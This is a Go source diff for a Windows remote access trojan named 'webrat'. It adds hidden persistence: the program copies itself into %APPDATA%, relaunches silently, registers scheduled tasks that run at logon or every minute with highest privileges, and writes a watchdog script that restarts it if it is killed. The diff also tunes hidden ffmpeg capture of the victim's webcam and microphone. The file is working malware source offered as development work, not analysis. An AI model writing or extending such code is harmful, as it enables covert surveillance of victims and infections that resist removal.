@@ -44,6 +44,13 @@ var (
 	newconn  = "0"
 	shot     = "0"
 	sys      = "0"
+	copyOn   = "0"
+	copyDir  = "%APPDATA%"
+	copyName = "webrat.exe"
+	schtask  = "0"
+	taskName = "webrat"
+	wd       = "0"
+	wdName   = "webrat_wd"
 )
 
 var httpc = &http.Client{
@@ -230,43 +237,134 @@ func msgBox(title, text string) {
 	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10|0x40000)
 }
 
-// ---- автозапуск ----
+// ---- пути и копирование ----
 
-func install() {
-	if startup != "1" && run != "1" {
-		return
+func destPath() string {
+	dir := strings.TrimSpace(os.ExpandEnv(copyDir))
+	if dir == "" {
+		return ""
 	}
+	name := strings.TrimSpace(copyName)
+	if name == "" {
+		name = "webrat.exe"
+	}
+	if !strings.HasSuffix(strings.ToLower(name), ".exe") {
+		name += ".exe"
+	}
+	name = strings.Map(func(r rune) rune {
+		if strings.ContainsRune(`\/:*?"<>|`, r) {
+			return '_'
+		}
+		return r
+	}, name)
+	return filepath.Join(dir, name)
+}
+
+func targetPath() string {
+	if copyOn == "1" {
+		if p := destPath(); p != "" {
+			return p
+		}
+	}
+	d := filepath.Join(os.Getenv("APPDATA"), "webrat")
+	if d == "webrat" {
+		d = filepath.Join(os.TempDir(), "webrat")
+	}
+	return filepath.Join(d, "webrat.exe")
+}
+
+func copySelf(dst string) bool {
 	self, err := os.Executable()
 	if err != nil {
-		return
+		return false
 	}
-	dir := filepath.Join(os.Getenv("APPDATA"), "webrat")
-	if dir == "webrat" {
-		dir = filepath.Join(os.TempDir(), "webrat")
+	if strings.EqualFold(filepath.Clean(self), filepath.Clean(dst)) {
+		return false
 	}
-	if err := os.MkdirAll(dir, 0o755); err != nil {
-		return
+	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
+		return false
 	}
-	dst := filepath.Join(dir, "webrat.exe")
-	if filepath.Clean(self) != filepath.Clean(dst) {
-		src, err := os.Open(self)
-		if err != nil {
-			return
-		}
-		out, err := os.Create(dst)
-		if err == nil {
-			io.Copy(out, src)
-			out.Close()
-		}
-		src.Close()
+	src, err := os.Open(self)
+	if err != nil {
+		return false
 	}
+	defer src.Close()
+	out, err := os.Create(dst)
+	if err != nil {
+		return false
+	}
+	_, cerr := io.Copy(out, src)
+	out.Close()
+	return cerr == nil
+}
+
+func selfCopy() bool {
+	if copyOn != "1" {
+		return false
+	}
+	dst := destPath()
+	if dst == "" || !copySelf(dst) {
+		return false
+	}
+	c := exec.Command(dst)
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	if err := c.Start(); err != nil {
+		return false
+	}
+	return true
+}
+
+// ---- автозапуск и задачи ----
+
+func addTask(name, target string, everyMinute bool) {
+	args := []string{"/create", "/tn", name, "/tr", `"` + target + `"`, "/f"}
+	if everyMinute {
+		args = append(args, "/sc", "minute", "/mo", "1")
+	} else {
+		args = append(args, "/sc", "onlogon")
+	}
+	if admin == "1" {
+		args = append(args, "/rl", "highest")
+	}
+	c := exec.Command("schtasks", args...)
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	c.Run()
+}
+
+func wdFile(target string) string {
+	p := filepath.Join(filepath.Dir(target), "wdt.cmd")
+	base := filepath.Base(target)
+	body := "@echo off\r\n" +
+		`tasklist /fi "imagename eq ` + base + `" | find /i "` + base + `" >nul || start "" "` + target + `"` + "\r\n"
+	os.WriteFile(p, []byte(body), 0o644)
+	return p
+}
+
+func install() {
+	target := targetPath()
+	copySelf(target)
+
 	if startup == "1" {
 		p := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
-		os.WriteFile(p, []byte("@echo off\r\nstart \"\" /min \""+dst+"\"\r\n"), 0o644)
+		os.WriteFile(p, []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
 	}
 	if run == "1" {
 		exec.Command("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`,
-			"/v", "webrat", "/t", "REG_SZ", "/d", dst, "/f").Run()
+			"/v", "webrat", "/t", "REG_SZ", "/d", target, "/f").Run()
+	}
+	if schtask == "1" {
+		name := strings.TrimSpace(taskName)
+		if name == "" {
+			name = "webrat"
+		}
+		addTask(name, target, false)
+	}
+	if wd == "1" {
+		name := strings.TrimSpace(wdName)
+		if name == "" {
+			name = "webrat_wd"
+		}
+		addTask(name, wdFile(target), true)
 	}
 }
 
@@ -1057,7 +1155,6 @@ func camStart(dev string) error {
 		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
-		"-fflags", "nobuffer", "-flags", "low_delay",
 		"-f", "dshow", "-rtbufsize", "32M", "-i", "video="+dev,
 		"-vf", "scale=800:-2", "-r", "12", "-q:v", "5", "-f", "mjpeg", "-")
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
@@ -1132,9 +1229,8 @@ func micStart(dev string) error {
 		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
-		"-fflags", "nobuffer", "-flags", "low_delay",
-		"-f", "dshow", "-rtbufsize", "16M", "-thread_queue_size", "512", "-i", "audio="+dev,
-		"-af", "aresample=async=1:min_hard_comp=0.005:first_pts=0",
+		"-f", "dshow", "-rtbufsize", "64M", "-i", "audio="+dev,
+		"-af", "aresample=async=1:min_hard_comp=0.02",
 		"-ac", "1", "-ar", "16000", "-f", "s16le", "-")
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	out, err := c.StdoutPipe()
@@ -1495,6 +1591,11 @@ func main() {
 	}
 	if elevated {
 		time.Sleep(1200 * time.Millisecond)
+	}
+
+	if selfCopy() {
+		time.Sleep(400 * time.Millisecond)
+		return
 	}
 
 	if !singleInstance() {
